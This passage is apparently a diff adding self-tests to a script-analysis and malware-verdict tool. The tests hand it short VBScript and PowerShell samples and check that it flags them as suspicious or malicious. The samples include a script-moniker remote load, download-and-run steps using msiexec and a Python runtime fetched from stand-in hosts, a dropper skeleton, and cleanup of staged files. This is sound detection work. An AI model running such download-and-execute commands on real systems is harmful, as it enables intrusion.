+             "Set ps = w.ExecQuery(\"SELECT * FROM Win32_Process WHERE Name = 'qZ7xK2mB9pL.exe'\")\n"
+             'For Each p In ps\n  p.Terminate\nNext\n'
+             'fso.DeleteFile "C:\\Users\\Public\\qZ7xK2mB9pL.exe"\nfso.DeleteFile "C:\\Users\\Public\\Rt5wQ8nZk.vbs"\n')
+    ctx = _vd_run_text(clean, "c.vbs")
+    assert {"artifact_cleanup", "public_staging"} <= set(ctx.findings), list(ctx.findings)
+    assert ctx.verdict["verdict"] == "Suspicious", ctx.verdict
+    drop = ('Set s = CreateObject("ADODB.Stream")\ns.Open\ns.SaveToFile "C:\\Users\\Public\\hello.txt", 2\n'
+            'ExecuteGlobal "WScript.Echo ""hello"""\nCreateObject("WScript.Shell").Run "notepad.exe", 1\n')
+    ctx = _vd_run_text(drop, "d.vbs")
+    assert "dropper_skeleton" in ctx.findings and ctx.verdict["verdict"] in ("Suspicious", "Malicious")
+    assert not _vd_random_name("hello") and not _vd_random_name("Document") and _vd_random_name("qZ7xK2mB9pL")
+
+
+@selftest("verdict: script: moniker, portable Python, download + LOLBin, RMM installer", "verdict")
+def _st_vd_network_traits() -> None:
+    ctx = _vd_run_text('Set o = GetObject("script:https://cdn.example.test/x.sct")\n', "m.vbs")
+    assert {"script_moniker", "download_execute"} <= set(ctx.findings) and ctx.verdict["verdict"] == "Malicious"
+    py = ('$u = "https://www.python.org/ftp/python/3.12.3/python-3.12.3-embed-amd64.zip"\n'
+          'Invoke-WebRequest $u -OutFile $env:TEMP\\p.zip\n'
+          'Invoke-WebRequest "https://cdn.example.test/hello.py" -OutFile $env:TEMP\\h.py\n'
+          'Start-Process "$env:TEMP\\p\\pythonw.exe" "$env:TEMP\\h.py"\n')
+    ctx = _vd_run_text(py, "py.ps1")
+    assert "python_runtime" in ctx.findings, list(ctx.findings)
+    lol = ('Invoke-WebRequest "https://cdn.example.test/setup.msi" -OutFile $env:TEMP\\s.msi\n'
+           'msiexec.exe /i $env:TEMP\\s.msi /qn\n')
+    ctx = _vd_run_text(lol, "l.ps1")
+    assert "download_lolbin_exec" in ctx.findings and ctx.findings["download_lolbin_exec"].severity == "critical"
+    rmm = ('Invoke-WebRequest "https://vendor.example.test/QuickSupport.exe" -OutFile C:\\T\\QuickSupport.exe\n'
+           'Start-Process C:\\T\\QuickSupport.exe\n')
+    ctx = _vd_run_text(rmm, "r.ps1")
+    assert "rmm_installer" in ctx.findings and ctx.verdict["verdict"] in ("Suspicious", "Malicious")
+    assert "PUA/RMM" in ctx.justification, ctx.justification
+
+
+@selftest("verdict: document hyperlinks are not macro network indicators", "verdict")
+def _st_vd_doclinks() -> None:
+    ctx = AnalysisContext(b"x", "book.xlsm")
+    try:
+        ctx.add_layer(b"PK")
+        ctx.layers[0].kind = "ooxml"
+        for i in range(5):
+            ctx.add_ioc("url", f"https://docs.example.test/d/{i}", "hyperlink relationship in xl/worksheets/s1.xml")
+        ctx.add_finding("autoexec_download", "Auto-exec macro with network indicators", "high", 35, "", (),
+                        "macros", "behaviour")
+        ctx.add_finding("vba_macros", "Document contains VBA macros", "medium", 15, "", (), "doc", "behaviour")
+        _vd_rule_doclink_guard(ctx)
+        assert ctx.findings["autoexec_download"].score == 0
+        ctx.verdict.update(compute_verdict(ctx))
+        assert ctx.verdict["verdict"] in ("Clean", "Suspicious") and ctx.verdict["score"] < 45, ctx.verdict
+        j = justify(ctx)
+        assert "5 hyperlinks" in j and "network indicator" not in j, j
+        ctx.add_ioc("url", "https://c2.example.test/p", "Layer 2 VBA macro")
+        ctx.findings["autoexec_download"].score = 35
+        _vd_rule_doclink_guard(ctx)
+        assert ctx.findings["autoexec_download"].score == 35
+    finally:
+        ctx.cleanup()
+
+
+@selftest("verdict: decoded child never says 'no obfuscation'; remote stage is not unknown", "verdict")
+def _st_vd_wording() -> None:
+    def dec(ctx: AnalysisContext, layer: Layer) -> list[Child] | None:
+        if "Write-Host" in layer.text:
+            return None
+        return [Child(b'Write-Host "hello"', "Base64 decode", "zz-dec", kind="script", lang="powershell")]
+    with _pl_isolated([_Entry("zz-dec", dec, 1, ("*",), "recipe")]):
+        ctx = run_analysis(b"$a = 'hello world'\n", "w.ps1", AnalysisOptions(), save=False)
+    ctx.cleanup()
+    assert len(ctx.layers) >= 2 and "no obfuscation" not in ctx.justification, ctx.justification
+    lyr = ctx.layers[0]
+    lyr.status, lyr.meta["remote_stage"] = "unknown_obfuscation", True
+    assert not _vd_unknown_layers(ctx)
+
+
+@selftest("verdict: script drops + runs a PE, padded payload, compacted padded text", "verdict")
+def _st_vd_drop_pe() -> None:
+    assert _vd_padded(b"MZ" + b"\x01" * 1000 + b"\x00" * (5 * 1024 * 1024))
+    assert not _vd_padded(random.Random(1).randbytes(5 * 1024 * 1024))
+    ctx = AnalysisContext(b"x", "d.vbs")
+    try:
+        ctx.add_layer(b'WScript.Echo "hello"')
+        ctx.layers[0].kind, ctx.layers[0].lang = "script", "vbscript"
+        for k in ("executable_payload", "emu_file_drop", "emu_spawn"):
+            ctx.add_finding(k, k, "medium", 10, "", (), "Layer 0", "behaviour")
+        _vd_rule_combined(ctx)
+        assert ctx.findings["script_drop_exec_pe"].severity == "critical"
+    finally:
+        ctx.cleanup()
+    big = ":" * 2_000_000 + '\nWScript.Echo "hello"\n' + 'x = 1\n' * 100_000
+    assert len(vd_compact_text(big)) < 200
